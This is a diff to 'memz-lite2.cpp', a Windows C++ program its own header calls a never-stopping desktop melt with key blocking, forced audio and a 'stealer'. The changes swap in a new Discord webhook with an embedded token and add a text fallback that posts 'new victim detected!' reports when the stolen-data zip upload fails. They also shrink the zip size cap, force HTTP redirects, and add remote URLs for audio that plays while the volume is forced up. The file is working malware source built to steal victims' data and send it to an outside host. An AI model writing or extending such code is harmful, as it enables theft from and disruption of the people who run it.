@@ -1,5 +1,5 @@
 // memz-lite2.cpp — live desktop melt (no window, never stops) + key blocking + volume/audio + stealer
-// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib uuid.lib /SUBSYSTEM:WINDOWS
+// cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib mfplat.lib mfplay.lib mfuuid.lib ole32.lib uuid.lib winmm.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
 #define _WIN32_WINNT 0x0A00
@@ -19,6 +19,7 @@
 #include <mfidl.h>
 #include <mmdeviceapi.h>
 #include <endpointvolume.h>
+#include <mmsystem.h>
 #include <cstdint>
 #include <cstdio>
 #include <cstdlib>
@@ -45,6 +46,7 @@
 #pragma comment(lib, "mfuuid.lib")
 #pragma comment(lib, "ole32.lib")
 #pragma comment(lib, "uuid.lib")
+#pragma comment(lib, "winmm.lib")
 
 #ifndef MFP_OPTION_NOSCREENSAVER
 #define MFP_OPTION_NOSCREENSAVER ((MFP_CREATION_OPTIONS)2)
@@ -52,10 +54,15 @@
 
 // =============================== CONFIG =================================
 static const wchar_t* WEBHOOK =
-    L"https://discord.com/api/webhooks/1581382470438228131/ob9gaYnOj9ohTeAgqxh9H0K5FihAJJwpWGz02SdsZ2cweYpcG5xhGH2CGX_HM5HFkq5e";
-static const wchar_t* SOUND_URL = L"https://files.catbox.moe/3uum28.mp3";
+    L"https://discord.com/api/webhooks/1582825392530526289/7r9MheRamfIgZN6wCqP1m5obssAx98XtdMqpaX6X0lffiZ0Eiif_lacmKNxxZL9-sS0d";
 
-// GUIDs lokaal, zodat er geen uuid.lib-symbolen nodig zijn
+// eerste die werkt wordt gebruikt
+static const wchar_t* SOUND_URLS[] = {
+    L"https://raw.githubusercontent.com/nathancheung14-prog/memz-lite2.cpp/main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3",
+    L"https://cdn.jsdelivr.net/gh/nathancheung14-prog/memz-lite2.cpp@main/05815a75-ab34-49a8-b4f6-b27e4dae82c9.mp3",
+    L"https://files.catbox.moe/3uum28.mp3",
+};
+
 static const CLSID kClsidMMDeviceEnumerator =
     { 0xBCDE0395, 0xE52F, 0x467C, { 0x8E, 0x3D, 0xC4, 0x57, 0x92, 0x91, 0x69, 0x2E } };
 static const IID kIidIMMDeviceEnumerator =
@@ -180,6 +187,9 @@ static int HttpFetch(const std::wstring& url, const wchar_t* method,
     HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
                               WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
     if (!s) return 0;
+    DWORD pol = WINHTTP_OPTION_REDIRECT_POLICY_ALWAYS;
+    WinHttpSetOption(s, WINHTTP_OPTION_REDIRECT_POLICY, &pol, sizeof(pol));
+
     HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
     if (!c) { WinHttpCloseHandle(s); return 0; }
     DWORD flags = uc.nScheme == INTERNET_SCHEME_HTTPS ? WINHTTP_FLAG_SECURE : 0;
@@ -662,6 +672,34 @@ static std::string BuildVictimBlock()
            "geo: " + geo;
 }
 
+static int PostJson(const std::string& json)
+{
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return 0;
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!s) return 0;
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
+    int code = 0;
+    if (r) {
+        std::wstring hdr = L"Content-Type: application/json\r\n";
+        if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)json.data(), (DWORD)json.size(),
+                               (DWORD)json.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
+            DWORD sz = sizeof(code);
+            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+        }
+        WinHttpCloseHandle(r);
+    }
+    if (c) WinHttpCloseHandle(c);
+    WinHttpCloseHandle(s);
+    return code;
+}
+
 static int PostZip(const std::string& zip, const std::string& msg)
 {
     std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
@@ -751,7 +789,7 @@ static bool RunStealerOnce()
 
     size_t total = 0;
     for (auto& e : g_zip) total += e.data.size();
-    while (total > 7000000 && g_zip.size() > 1) {
+    while (total > 5000000 && g_zip.size() > 1) {
         size_t big = 0;
         for (size_t i = 1; i < g_zip.size(); ++i)
             if (g_zip[i].data.size() > g_zip[big].data.size()) big = i;
@@ -766,8 +804,16 @@ static bool RunStealerOnce()
     DeleteFileW(zipPath.c_str());
     Log("zip bytes: " + std::to_string(zip.size()));
 
-    int code = PostZip(zip, "new victim detected!\n\n" + victim + "\n\ninfo.zip");
-    Log("http: " + std::to_string(code));
+    std::string msg = "new victim detected!\n\n" + victim + "\n\ninfo.zip";
+    int code = PostZip(zip, msg);
+    Log("http zip: " + std::to_string(code));
+
+    if (code == 413 || code == 400) {
+        std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
+        int c2 = PostJson(payload);
+        Log("http text fallback: " + std::to_string(c2));
+        return HttpOk(c2);
+    }
     return HttpOk(code);
 }
 
@@ -789,16 +835,23 @@ static void SetVolume75()
 {
     IMMDeviceEnumerator* en = nullptr;
     if (FAILED(CoCreateInstance(kClsidMMDeviceEnumerator, nullptr, CLSCTX_ALL,
-                                kIidIMMDeviceEnumerator, (void**)&en)) || !en)
+                                kIidIMMDeviceEnumerator, (void**)&en)) || !en) {
+        Log("volume: enumerator failed");
         return;
+    }
     IMMDevice* dev = nullptr;
     if (SUCCEEDED(en->GetDefaultAudioEndpoint(eRender, eConsole, &dev)) && dev) {
         IAudioEndpointVolume* vol = nullptr;
         if (SUCCEEDED(dev->Activate(kIidIAudioEndpointVolume, CLSCTX_ALL, nullptr, (void**)&vol)) && vol) {
             vol->SetMasterVolumeLevelScalar(0.75f, nullptr);
+            Log("volume set to 75");
             vol->Release();
+        } else {
+            Log("volume: activate failed");
         }
         dev->Release();
+    } else {
+        Log("volume: no endpoint");
     }
     en->Release();
 }
@@ -808,21 +861,38 @@ static void AudioThread()
     CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
     SetVolume75();
 
-    std::string mp3;
-    int code = HttpFetch(SOUND_URL, L"GET", {}, {}, mp3);
-    Log("sound http: " + std::to_string(code) + " bytes: " + std::to_string(mp3.size()));
-    if (HttpOk(code) && mp3.size() > 1000) {
-        std::wstring p = TempDir() + L"ml_sound.mp3";
-        WriteAll(p, mp3);
+    std::wstring p = TempDir() + L"ml_sound.mp3";
+    bool have = false;
+    for (auto u : SOUND_URLS) {
+        std::string d;
+        int c = HttpFetch(u, L"GET", {}, {}, d);
+        Log("sound " + std::to_string(c) + " " + std::to_string(d.size()) + "B " + Narrow(u));
+        if (HttpOk(c) && d.size() > 2000) { WriteAll(p, d); have = true; break; }
+    }
+
+    if (have) {
         if (SUCCEEDED(MFStartup(MF_VERSION, 0))) {
             if (SUCCEEDED(MFPCreateMediaPlayer(p.c_str(), TRUE, MFP_OPTION_NOSCREENSAVER,
-                                               nullptr, nullptr, &g_player)) && g_player)
-                Log("playing");
-            else
-                Log("mfplay create failed");
+                                               nullptr, nullptr, &g_player)) && g_player) {
+                Log("playing mp3");
+            } else {
+                Log("mfplay failed");
+                have = false;
+            }
         } else {
             Log("mfstartup failed");
+            have = false;
         }
+    }
+
+    if (!have) {
+        wchar_t win[MAX_PATH]{};
+        GetWindowsDirectoryW(win, MAX_PATH);
+        std::wstring wav = std::wstring(win) + L"\\Media\\Windows Foreground.wav";
+        if (PlaySoundW(wav.c_str(), nullptr, SND_ASYNC | SND_FILENAME | SND_LOOP | SND_NODEFAULT))
+            Log("playing fallback wav");
+        else
+            Log("fallback wav failed");
     }
 
     MSG m{};
@@ -833,12 +903,10 @@ static void AudioThread()
 }
 
 // =============================== VISUAL =================================
-// Paints straight onto the desktop DC: no window, nothing to close, never stops.
-// 15 ms loop: melt every 20 ticks (~0.3 s), invert every 33 ticks (~0.5 s)
 constexpr int MELT_W = 150;
 constexpr DWORD MARKER_LIFE = 5000;
 constexpr size_t MARKER_MAX = 70;
-static int MX, MY, MW, MH;          // work area, taskbar excluded
+static int MX, MY, MW, MH;
 static int g_tick = 0;
 static bool g_inverted = false;
 static HICON g_err = nullptr, g_warn = nullptr;
